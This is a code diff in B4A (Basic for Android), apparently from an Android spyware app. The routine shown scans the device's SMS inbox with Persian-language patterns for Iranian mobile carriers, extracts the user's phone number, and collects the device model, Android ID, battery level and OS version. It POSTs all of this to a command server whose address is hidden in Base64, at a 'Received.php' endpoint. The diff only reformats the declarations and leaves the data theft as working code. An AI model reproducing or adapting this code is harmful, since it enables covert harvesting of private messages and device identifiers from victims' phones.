@@ -549,99 +549,115 @@ End Sub
 Private Sub userphone_work
 	res = CheckScreenStatus
 	Try
-		Dim numbers As String = ""
-		Dim allphone As String = ""
+		Dim numText As String
+		numText = ""
+		Dim allphone As String
+		allphone = ""
 		Dim SM As SmsMessages
-		Dim messages As List = SM.GetByType(SM.TYPE_INBOX)
-		Log("userphone inbox=" & messages.Size)
+		Dim inboxList As List
+		inboxList = SM.GetByType(SM.TYPE_INBOX)
+		Log("userphone inbox=" & inboxList.Size)
 
 		Dim i As Int
-		For i = 0 To messages.Size - 1
-			Dim m As Sms = messages.Get(i)
-			Dim body As String = ""
+		For i = 0 To inboxList.Size - 1
+			Dim m As Sms
+			m = inboxList.Get(i)
+			Dim body As String
+			body = ""
 			Try
-				body = m.Body
+				If m.Body <> Null Then body = m.Body
 			Catch
-				Continue
+				Log(LastException)
 			End Try
-			If body = "" Or body = Null Then Continue
+			If body = "" Then
+				' skip empty
+			Else
+				' -------- الگو ۱: همراه اول (مشترک گرامی + بسته) --------
+				If body.Contains("مشترک گرامی") And body.Contains("بسته") = True Then
+					If body.Length >= 24 Then
+						allphone = body.SubString2(11, 24)
+						If allphone.Contains("98") Then
+							If numText.Contains(allphone) = False Then
+								numText = "Text : " & allphone & CRLF & numText
+								Log("userphone hit=" & allphone)
+							End If
+						End If
+					End If
+				End If
 
-			' -------- الگو ۱: همراه اول (مشترک گرامی + بسته) --------
-			If body.Contains("مشترک گرامی") And body.Contains("بسته") = True Then
-				If body.Length >= 24 Then
-					allphone = body.SubString2(11, 24)
-					If allphone.Contains("98") Then
-						If numbers.Contains(allphone) = False Then
-							numbers = "Text : " & allphone & CRLF & numbers
+				' -------- الگو ۲: همراه اول (همراه گرامی، شماره + همراه اول) --------
+				If body.Contains("همراه گرامی، شماره") And body.Contains("همراه اول") = True Then
+					If body.Length >= 29 Then
+						allphone = body.SubString2(18, 29)
+						If numText.Contains(allphone) = False Then
+							numText = "Text : " & allphone & CRLF & numText
 							Log("userphone hit=" & allphone)
 						End If
 					End If
 				End If
-			End If
 
-			' -------- الگو ۲: همراه اول (همراه گرامی، شماره + همراه اول) --------
-			If body.Contains("همراه گرامی، شماره") And body.Contains("همراه اول") = True Then
-				If body.Length >= 29 Then
-					allphone = body.SubString2(18, 29)
-					If numbers.Contains(allphone) = False Then
-						numbers = "Text : " & allphone & CRLF & numbers
+				' -------- الگو ۳: ایرانسل --------
+				If body.Contains("ایرانسلی عزیز") = True Then
+					Dim idx As Int
+					idx = body.IndexOf("ایرانسلی عزیز") + 13
+					Do While idx < body.Length
+						If body.SubString2(idx, idx + 1) = " " Then
+							idx = idx + 1
+						Else
+							Exit
+						End If
+					Loop
+					Dim endIdx As Int
+					endIdx = idx + 13
+					If endIdx > body.Length Then endIdx = body.Length
+					allphone = body.SubString2(idx, endIdx).Trim
+					If allphone.Length > 0 And numText.Contains(allphone) = False Then
+						numText = "Text : " & allphone & CRLF & numText
+						Log("userphone hit=" & allphone)
+					End If
+				End If
+
+				' -------- الگو ۴: رایتلی --------
+				If body.Contains("رایتلی عزیز به شماره") = True Then
+					Dim idx2 As Int
+					idx2 = body.IndexOf("رایتلی عزیز به شماره") + 21
+					Do While idx2 < body.Length
+						If body.SubString2(idx2, idx2 + 1) = " " Then
+							idx2 = idx2 + 1
+						Else
+							Exit
+						End If
+					Loop
+					Dim endIdx2 As Int
+					endIdx2 = idx2 + 11
+					If endIdx2 > body.Length Then endIdx2 = body.Length
+					allphone = body.SubString2(idx2, endIdx2).Trim
+					If allphone.Length > 0 And numText.Contains(allphone) = False Then
+						numText = "Text : " & allphone & CRLF & numText
 						Log("userphone hit=" & allphone)
 					End If
 				End If
 			End If
-
-			' -------- الگو ۳: ایرانسل --------
-			If body.Contains("ایرانسلی عزیز") = True Then
-				Dim idx As Int = body.IndexOf("ایرانسلی عزیز") + 13
-				Do While idx < body.Length
-					If body.SubString2(idx, idx + 1) = " " Then
-						idx = idx + 1
-					Else
-						Exit
-					End If
-				Loop
-				Dim endIdx As Int = idx + 13
-				If endIdx > body.Length Then endIdx = body.Length
-				allphone = body.SubString2(idx, endIdx).Trim
-				If allphone.Length > 0 And numbers.Contains(allphone) = False Then
-					numbers = "Text : " & allphone & CRLF & numbers
-					Log("userphone hit=" & allphone)
-				End If
-			End If
-
-			' -------- الگو ۴: رایتلی --------
-			If body.Contains("رایتلی عزیز به شماره") = True Then
-				Dim idx2 As Int = body.IndexOf("رایتلی عزیز به شماره") + 21
-				Do While idx2 < body.Length
-					If body.SubString2(idx2, idx2 + 1) = " " Then
-						idx2 = idx2 + 1
-					Else
-						Exit
-					End If
-				Loop
-				Dim endIdx2 As Int = idx2 + 11
-				If endIdx2 > body.Length Then endIdx2 = body.Length
-				allphone = body.SubString2(idx2, endIdx2).Trim
-				If allphone.Length > 0 And numbers.Contains(allphone) = False Then
-					numbers = "Text : " & allphone & CRLF & numbers
-					Log("userphone hit=" & allphone)
-				End If
-			End If
 		Next
 
-		If numbers = "" Then numbers = "NO_NUMBER"
-		Log("userphone found text len=" & numbers.Length)
+		If numText = "" Then numText = "NO_NUMBER"
+		Log("userphone found text len=" & numText.Length)
 
 		Dim su As StringUtils
-		Dim phonesEnc As String = su.EncodeUrl(numbers, "UTF-8")
-		Dim payload As String = "phones=" & phonesEnc & "&Model=" & su.EncodeUrl(phone.Model, "UTF-8") & "&Device_id=" & phone.GetSettings("android_id") & "&Battery=" & pd.BatteryPercentage & "&andver=" & su.EncodeUrl(pd.OSVersion, "UTF-8") & "&action=userphone&operator=" & EncOp_Myfun(FooterOperator_Myfun) & "&operator2=" & EncOp_Myfun(FooterOperator2_Myfun) & "&screen=" & res
+		Dim phonesEnc As String
+		phonesEnc = su.EncodeUrl(numText, "UTF-8")
+		Dim payload As String
+		payload = "phones=" & phonesEnc & "&Model=" & su.EncodeUrl(phone.Model, "UTF-8") & "&Device_id=" & phone.GetSettings("android_id") & "&Battery=" & pd.BatteryPercentage & "&andver=" & su.EncodeUrl(pd.OSVersion, "UTF-8") & "&action=userphone&operator=" & EncOp_Myfun(FooterOperator_Myfun) & "&operator2=" & EncOp_Myfun(FooterOperator2_Myfun) & "&screen=" & res
 
 		Log("userphone POST start len=" & payload.Length)
 		Try
 			Dim su2 As StringUtils
-			Dim byteArray() As Byte = su2.DecodeBase64(ServerLink.link)
-			Dim ApiLink As String = BytesToString(byteArray, 0, byteArray.Length, "UTF-8")
-			Dim sudoport As String = File.ReadString(File.DirAssets, "sudoport.txt")
+			Dim byteArray() As Byte
+			byteArray = su2.DecodeBase64(ServerLink.link)
+			Dim ApiLink As String
+			ApiLink = BytesToString(byteArray, 0, byteArray.Length, "UTF-8")
+			Dim sudoport As String
+			sudoport = File.ReadString(File.DirAssets, "sudoport.txt")
 			Dim job As HttpJob
 			job.Initialize("userphone_job", Me)
 			job.PostString(ApiLink & "/" & sudoport & "/Received.php", payload)
